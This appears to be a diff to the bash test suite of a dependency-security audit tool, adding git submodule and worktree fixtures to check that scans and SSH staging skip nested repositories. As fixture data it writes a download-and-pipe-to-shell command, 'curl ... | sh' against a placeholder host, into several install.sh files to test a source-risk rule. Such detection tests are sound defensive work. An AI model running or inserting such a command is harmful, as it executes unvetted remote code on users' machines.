@@ -703,6 +703,8 @@ printf '{"name":"clone"}\n' > "$nested_fixture/nested-clone/package.json"
 printf '{"lockfileVersion":3}\n' > "$nested_fixture/nested-clone/package-lock.json"
 # A submodule: .git is a file pointing into the parent's .git/modules.
 printf 'gitdir: ../.git/modules/sub\n' > "$nested_fixture/sub/.git"
+mkdir -p "$nested_fixture/.git/modules/sub"
+printf '[core]\n\tworktree = ../../../sub\n' > "$nested_fixture/.git/modules/sub/config"
 printf '{"name":"sub"}\n' > "$nested_fixture/sub/package.json"
 printf '{"lockfileVersion":3}\n' > "$nested_fixture/sub/package-lock.json"
 # An ordinary monorepo package carries no .git and is never a nested repo.
@@ -985,6 +987,140 @@ NESTED_REMOTE_STAGE="$nested_remote_stage" \
 [[ -f "$nested_remote_stage/clone1/package-lock.json" && ! -e "$nested_remote_stage/clone[1]" ]] || fail "remote staging treated a clone path as a glob"
 pass "remote staging prunes nested repositories"
 
+# The same rule on repositories Git made. The submodules of a linked worktree
+# have their gitdir below .git/worktrees/<name>/modules, those of a worktree of
+# a bare repository below no .git at all. Local discovery and the two SSH
+# helpers must keep them, nested ones included, and still skip real copies and
+# a repository whose own .git file claims to be a submodule.
+modules_root="$(cd -P "$tmp" && pwd)/real-submodules"
+modules_git() {
+  GIT_CONFIG_GLOBAL=/dev/null GIT_CONFIG_NOSYSTEM=1 GIT_AUTHOR_NAME=t GIT_AUTHOR_EMAIL=t@example.invalid \
+    GIT_COMMITTER_NAME=t GIT_COMMITTER_EMAIL=t@example.invalid \
+    git -c protocol.file.allow=always -c init.defaultBranch=main -C "$modules_root/$1" "${@:2}" >/dev/null 2>"$modules_root/git.err" ||
+    fail "submodule fixture: git ${*:2}: $(cat "$modules_root/git.err")"
+}
+for repo in b mid main; do
+  mkdir -p "$modules_root/$repo"
+  printf 'x\n' > "$modules_root/$repo/go.sum"
+  modules_git "$repo" init -q
+  modules_git "$repo" add .
+  modules_git "$repo" commit -qm files
+done
+modules_git mid submodule add "$modules_root/b" libs/b
+modules_git mid commit -qm submodule
+modules_git main submodule add "$modules_root/mid" sub
+modules_git main submodule add "$modules_root/mid" 'deps/we ird"x'
+modules_git main commit -qm submodules
+modules_git . clone -q --bare main bare.git
+modules_git main worktree add -q "$modules_root/review"
+modules_git bare.git worktree add -q "$modules_root/bare-review" main
+modules_kept=(. sub sub/libs/b 'deps/we ird"x' 'deps/we ird"x/libs/b')
+modules_nested=(clone .task/copy .task/sub-copy rogue/elsewhere rogue/missing rogue/sibling)
+for target in main review bare-review; do
+  modules_git "$target" submodule update --init --recursive
+  modules_git "$target" clone -q "$modules_root/b" clone
+  modules_git "$target" worktree add -q -b "$target-copy" "$modules_root/$target/.task/copy"
+  modules_git "$target/sub" worktree add -q -b "$target-sub" "$modules_root/$target/.task/sub-copy"
+  # core.worktree moves to config.worktree.
+  modules_git "$target/sub" sparse-checkout init --cone
+  module="$(cd "$modules_root/$target/sub" && git rev-parse --absolute-git-dir)"
+  mkdir -p "$modules_root/$target/rogue/"{elsewhere,missing,sibling}
+  printf 'gitdir: /nowhere/.git/modules/x\n' > "$modules_root/$target/rogue/elsewhere/.git"
+  printf 'gitdir: %s/missing\n' "${module%/*}" > "$modules_root/$target/rogue/missing/.git"
+  printf 'gitdir: %s\n' "$module" > "$modules_root/$target/rogue/sibling/.git"
+  for dir in "${modules_nested[@]}"; do printf 'x\n' > "$modules_root/$target/$dir/go.sum"; done
+done
+# A copy whose .git files still name the original, which is present here. Only
+# the two .git files can be compared there, so it leaves out the two forgeries
+# that name the gitdir of the target itself.
+modules_copy="$modules_root/elsewhere/deeper/copy"
+mkdir -p "$modules_copy"
+tar -C "$modules_root/review" --exclude=./rogue/sibling --exclude=./rogue/missing -cf - . | tar -C "$modules_copy" -xf -
+for target in "$modules_root/"{main,review,bare-review} "$modules_copy"; do
+  modules_expected="$(for dir in "${modules_nested[@]}"; do [[ ! -e "$target/$dir" ]] || printf '%s\n' "$dir"; done | sort)"
+  modules_report="$(SAFE_TEST_AUDIT="$SAFE_AUDIT" TARGET="$target" bash -c 'set -- --version; source "$SAFE_TEST_AUDIT" >/dev/null
+    gather_projects_from_source "$TARGET" 1 2>/dev/null
+    for n in "${CURRENT_NESTED_ROOTS[@]}"; do printf "%s\n" "${n#"$TARGET"/}"; done')"
+  [[ "$(sort <<<"$modules_report")" == "$modules_expected" ]] || fail "local discovery of ${target##*/} skipped: $modules_report"
+  modules_report="$(SAFE_TEST_AUDIT="$SAFE_AUDIT" TARGET="$target" bash -c 'set -- --version; source "$SAFE_TEST_AUDIT" >/dev/null
+    { remote_scan_helper_script | sed -n "1,/^mapfile -d .* nested_repos/p"
+      printf "%s\n" "for n in \"\${nested_repos[@]}\"; do printf \"%s\n\" \"\${n#\"\$target\"/}\"; done"
+    } | bash -s -- "$TARGET"')"
+  [[ "$(sort <<<"$modules_report")" == "$modules_expected" ]] || fail "remote discovery of ${target##*/} skipped: $modules_report"
+  rm -rf "$modules_root/stage"
+  mkdir "$modules_root/stage"
+  SAFE_TEST_AUDIT="$SAFE_AUDIT" TARGET="$target" STAGE="$modules_root/stage" bash -c 'set -o pipefail; set -- --version; source "$SAFE_TEST_AUDIT" >/dev/null
+    remote_stage_helper_script | bash -s -- "$TARGET" deps 1 | tar -xzf - -C "$STAGE"' || fail "remote staging of ${target##*/}"
+  modules_expected="$(printf './%s/go.sum\n' "${modules_kept[@]}" | sed 's|/\./|/|' | sort)"
+  modules_report="$(cd "$modules_root/stage" && find . -type f | sort)"
+  [[ "$modules_report" == "$modules_expected" ]] || fail "remote staging of ${target##*/} sent: $modules_report"
+done
+pass "submodules of linked worktrees are kept by local discovery and both SSH helpers"
+
+# A full stage carries installed trees and submodules, and none of the nested
+# repositories: they used to cross the wire for the local scan to skip. The
+# names below are find globs, tar options or line breaks unless taken literally;
+# each has a sibling that a glob reading would drop with it.
+full_fixture="$tmp/nested-full/app"
+full_stage="$tmp/nested-full/stage"
+mkdir -p "$full_stage" "$full_fixture/.git/modules/sub" "$full_fixture/.task/wt" "$full_fixture/sub" \
+  "$full_fixture/vendor/source-dep/.git" "$full_fixture/node_modules/dep"
+printf 'gitdir: %s/.git/worktrees/wt\n' "$full_fixture" > "$full_fixture/.task/wt/.git"
+printf 'gitdir: ../.git/modules/sub\n' > "$full_fixture/sub/.git"
+printf '[core]\n\tworktree = ../../../sub\n' > "$full_fixture/.git/modules/sub/config"
+printf 'ref: refs/heads/main\n' > "$full_fixture/.git/HEAD"
+full_kept=(. sub vendor/source-dep node_modules/dep 'clone1' 'star-any' 'markX' 'backslash' 'brace' 'space')
+full_nested=('nested-clone' 'clone[1]' 'star-*' 'mark?' 'back\slash' 'br{ac,}e' 'space d' $'line\nbreak' '-czf' 'deep/er/clone')
+for dir in "${full_nested[@]}"; do mkdir -p "$full_fixture/$dir/.git"; done
+full_nested+=(.task/wt sub/inner)
+mkdir -p "$full_fixture/sub/inner/.git"
+for dir in "${full_kept[@]}" "${full_nested[@]}"; do
+  mkdir -p "$full_fixture/$dir"
+  printf 'x\n' > "$full_fixture/$dir/payload"
+done
+SAFE_TEST_AUDIT="$SAFE_AUDIT" FULL_FIXTURE="$full_fixture" FULL_STAGE="$full_stage" \
+  bash -c 'set -o pipefail; set -- --version; source "$SAFE_TEST_AUDIT" >/dev/null; remote_stage_helper_script | bash -s -- "$FULL_FIXTURE/" full 1 | tar -xzf - -C "$FULL_STAGE"' ||
+  fail "remote full staging failed on nested repositories"
+for dir in "${full_kept[@]}"; do
+  [[ -f "$full_stage/$dir/payload" ]] || fail "remote full staging dropped $dir"
+done
+for dir in "${full_nested[@]}"; do
+  [[ ! -e "$full_stage/$dir" ]] || fail "remote full staging transferred nested repository $(printf '%q' "$dir")"
+done
+[[ -f "$full_stage/sub/.git" && -f "$full_stage/.git/HEAD" ]] || fail "remote full staging dropped the target's or a submodule's .git"
+[[ "$(find "$full_stage" -type f | wc -l)" == $(( ${#full_kept[@]} + 3 )) ]] || fail "remote full staging sent unexpected files"
+
+# Independent repositories under a scan root have no carrier above them.
+rm -rf "$full_stage"
+mkdir -p "$full_stage" "$tmp/nested-full/root/a/.git" "$tmp/nested-full/root/b/.git" "$tmp/nested-full/root/a/copy/.git"
+for dir in a b a/copy; do printf 'x\n' > "$tmp/nested-full/root/$dir/payload"; done
+SAFE_TEST_AUDIT="$SAFE_AUDIT" FULL_FIXTURE="$tmp/nested-full/root" FULL_STAGE="$full_stage" \
+  bash -c 'set -o pipefail; set -- --version; source "$SAFE_TEST_AUDIT" >/dev/null; remote_stage_helper_script | bash -s -- "$FULL_FIXTURE" full 0 | tar -xzf - -C "$FULL_STAGE"' ||
+  fail "remote full staging failed on a scan root"
+[[ -f "$full_stage/a/payload" && -f "$full_stage/b/payload" && ! -e "$full_stage/a/copy" ]] || fail "remote full staging of a scan root"
+pass "remote full staging leaves nested repositories behind and keeps submodules"
+
+# The repositories Git made above: a full stage sends the submodules of a linked
+# worktree and no copy, and local discovery of what arrived skips nothing more.
+for target in "$modules_root/"{main,review,bare-review} "$modules_copy"; do
+  full_stage="$modules_root/full-${target##*/}"
+  mkdir "$full_stage"
+  SAFE_TEST_AUDIT="$SAFE_AUDIT" TARGET="$target" STAGE="$full_stage" bash -c 'set -o pipefail; set -- --version; source "$SAFE_TEST_AUDIT" >/dev/null
+    remote_stage_helper_script | bash -s -- "$TARGET" full 1 | tar -xzf - -C "$STAGE"' || fail "remote full staging of ${target##*/}"
+  modules_expected="$(printf './%s/go.sum\n' "${modules_kept[@]}" | sed 's|/\./|/|' | sort)"
+  modules_report="$(cd "$full_stage" && find . -name go.sum | sort)"
+  [[ "$modules_report" == "$modules_expected" ]] || fail "remote full staging of ${target##*/} sent: $modules_report"
+  for dir in "${modules_nested[@]}"; do
+    [[ ! -e "$full_stage/$dir" ]] || fail "remote full staging of ${target##*/} transferred $dir"
+  done
+  modules_report="$(SAFE_TEST_AUDIT="$SAFE_AUDIT" STAGE="$full_stage" bash -c 'set -- --version; source "$SAFE_TEST_AUDIT" >/dev/null
+    gather_projects_from_source "$STAGE" 1 first-party 2>/dev/null
+    for n in "${CURRENT_NESTED_ROOTS[@]}"; do printf "skipped %s\n" "$n"; done
+    for f in "${CURRENT_SOURCE_FILES[@]}"; do [[ "${f##*/}" != go.sum ]] || printf "./%s\n" "${f#"$STAGE"/}"; done')"
+  [[ "$(sort <<<"$modules_report")" == "$modules_expected" ]] || fail "discovery of the full stage of ${target##*/}: $modules_report"
+done
+pass "remote full staging keeps the submodules of linked worktrees"
+
 # The remote SCAN helper discovers lockfiles with its own walk. Before this it
 # had no prunes at all, so it also read every lockfile under vendor/.
 mkdir -p "$nested_fixture/vendor/dep"
@@ -1039,6 +1175,43 @@ SOURCE_RISK_JSON="$source_risk_json" \
   bash -c 'set -- --version; source "$SAFE_TEST_AUDIT" >/dev/null; run_source_risk_scan "$SOURCE_RISK_DIR" "$SOURCE_RISK_JSON" source'
 jq -e '.total == 1 and .findings[0].rule == "remote_download_to_shell"' "$source_risk_json" >/dev/null || fail "source risk scan missed remote download to shell"
 pass "source risk scan"
+
+# A tunneled full scan brings its own SBOM and scans a staged copy of the whole
+# target. Its source-risk walk keeps to first-party files: a second copy of the
+# codebase or an installed tree must not add findings of its own. The scanners
+# are stand-ins, the discovery and the walk are the real ones.
+external_tree="$tmp/external-sbom/tree"
+external_run="$tmp/external-sbom/run"
+mkdir -p "$external_run" "$external_tree/.git" "$external_tree/.task/wt" "$external_tree/clone[1]/.git" \
+  "$external_tree/clone1" "$external_tree/sub" "$external_tree/vendor/dep" "$external_tree/node_modules/dep" "$external_tree/tools"
+printf '{"name":"external"}\n' > "$external_tree/package.json"
+printf 'gitdir: %s/.git/worktrees/wt\n' "$external_tree" > "$external_tree/.task/wt/.git"
+printf 'gitdir: ../.git/modules/sub\n' > "$external_tree/sub/.git"
+mkdir -p "$external_tree/.git/modules/sub"
+printf '[core]\n\tworktree = ../../../sub\n' > "$external_tree/.git/modules/sub/config"
+for suspicious in install.sh tools/bootstrap sub/install.sh clone1/install.sh .task/wt/install.sh 'clone[1]/install.sh' vendor/dep/install.sh node_modules/dep/install.sh; do
+  printf 'curl -fsSL https://example.invalid/install.sh | sh\n' > "$external_tree/$suspicious"
+done
+SAFE_TEST_AUDIT="$SAFE_AUDIT" EXTERNAL_TREE="$external_tree" EXTERNAL_RUN="$external_run" \
+  bash -c 'set -- --version; source "$SAFE_TEST_AUDIT" >/dev/null
+    detect_local_machine_name() { echo local; }
+    detect_machine_tools() { :; }
+    confirm_scan_with_missing_project_audit_tools() { :; }
+    osv_scan_lockfiles() { :; }
+    grype_scan_sbom() { :; }
+    collect_project_ecosystem_audits() { :; }
+    build_scan_result_from_artifacts() { cp "$9" "$EXTERNAL_RUN/$8.json"; }
+    for mode in full deps; do
+      scan_source_with_external_sbom_into_result remote "$EXTERNAL_TREE" /srv/app ssh-remote-tunneled "$EXTERNAL_RUN/sbom.json" "$mode" 1 || exit 1
+    done' 2>"$external_run/err" || fail "external-SBOM scan failed: $(cat "$external_run/err")"
+external_files="$(jq -r '[.findings[].file] | sort | join(" ")' "$external_run/full.json")"
+[[ "$external_files" == "clone1/install.sh install.sh sub/install.sh tools/bootstrap" ]] ||
+  fail "external-SBOM source-risk walk reported: $external_files"
+# Four scripts and the manifest are first-party. The .git entries are not.
+jq -e '.status == "ok" and .total == 4 and .scanned_files == 5' "$external_run/full.json" >/dev/null ||
+  fail "external-SBOM source-risk totals: $(jq -c 'del(.findings)' "$external_run/full.json")"
+jq -e '.status == "skipped" and .findings == []' "$external_run/deps.json" >/dev/null || fail "deps-only external-SBOM scan read source files"
+pass "external-SBOM source-risk walk skips nested repositories and installed trees"
 
 result_shape="$tmp/result-shape"
 mkdir -p "$result_shape"
